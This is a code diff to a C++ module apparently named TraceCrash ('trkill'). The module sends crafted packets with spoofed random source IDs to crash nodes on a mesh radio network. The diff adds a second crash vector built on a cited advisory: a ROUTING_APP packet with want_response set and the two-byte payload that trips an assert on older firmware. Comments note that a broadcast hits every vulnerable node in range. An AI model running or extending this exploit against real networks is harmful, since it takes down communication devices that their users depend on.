@@ -56,6 +56,11 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   target_ = cmd.target;
   baseFrom_ = cmd.from;
   randomFrom_ = (cmd.from == 0);
+  // Crash-vector checkboxes; both unset = traceroute only (the classic).
+  vecT_ = cmd.traceroute;
+  vecR_ = cmd.routing;
+  if (!vecT_ && !vecR_) vecT_ = true;
+  cur_ = 0;
   channel_ = cmd.channel ? (uint8_t)cmd.channel : 0x08;
   keyLen_ = cmd.key.size > sizeof(key_) ? sizeof(key_) : cmd.key.size;
   memcpy(key_, cmd.key.bytes, keyLen_);
@@ -63,8 +68,9 @@ void TraceCrash::applyCmd(const uint8_t *data, size_t len) {
   interval_ = cmd.interval_ms ? (int)cmd.interval_ms : 500;
   active_ = true;
   last_ = 0;  // fire on the next tick
-  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d", target_,
-       randomFrom_ ? "random" : "pinned", channel_, count_, interval_);
+  logf("trkill: start target=0x%08x from=%s ch=0x%02x count=%d interval=%d vectors=%s%s%s", target_,
+       randomFrom_ ? "random" : "pinned", channel_, count_, interval_,
+       vecT_ ? "traceroute" : "", (vecT_ && vecR_) ? "+" : "", vecR_ ? "routing" : "");
 }
 
 void TraceCrash::tick() {
@@ -75,7 +81,11 @@ void TraceCrash::tick() {
   // An unknown source is the whole point (the victim can't route the reply back
   // and wedges). Random high-bit id => never 0, never a node it knows.
   uint32_t from = randomFrom_ ? (esp_random() | 0x80000000u) : baseFrom_;
-  fireOne(from);
+  // Round-robin over the enabled crash vectors, one packet per interval.
+  int n = (vecT_ ? 1 : 0) + (vecR_ ? 1 : 0);
+  int pick = cur_++ % n;
+  if (vecT_ && pick-- == 0) fireOne(from);
+  else if (vecR_ && pick-- == 0) fireRouting(from);
   if (count_ > 0 && --count_ == 0) active_ = false;
 }
 
@@ -93,6 +103,26 @@ void TraceCrash::fireOne(uint32_t from) {
   o.keyLen = keyLen_;
   o.portnum = 70;          // TRACEROUTE_APP
   o.wantResponse = true;   // makes the victim build+send a reply
+  meshSendPacket(bus_, o);
+}
+
+void TraceCrash::fireRouting(uint32_t from) {
+  // GHSA-4q84-546j-3mf5: Data{portnum=ROUTING_APP(5), want_response=true}
+  // carrying Routing{error_reason=NO_RESPONSE(8)} (bytes `18 08`). On firmware
+  // before dc100e4d3 (2025-03-16) RoutingModule::allocReply() hits assert(0)
+  // for portnum==ROUTING_APP with want_response set. Reproduced in the fuzz
+  // harness at 1640fb105; broadcast reaches every vulnerable node in range.
+  static const uint8_t pl[2] = {0x18, 0x08};
+  MeshSendOpts o;
+  o.to = target_;
+  o.from = from;
+  o.channel = channel_;
+  o.key = key_;
+  o.keyLen = keyLen_;
+  o.portnum = 5;           // ROUTING_APP
+  o.payload = pl;
+  o.payloadLen = sizeof(pl);
+  o.wantResponse = true;   // triggers the allocReply() assert
   meshSendPacket(bus_, o);
 }
 
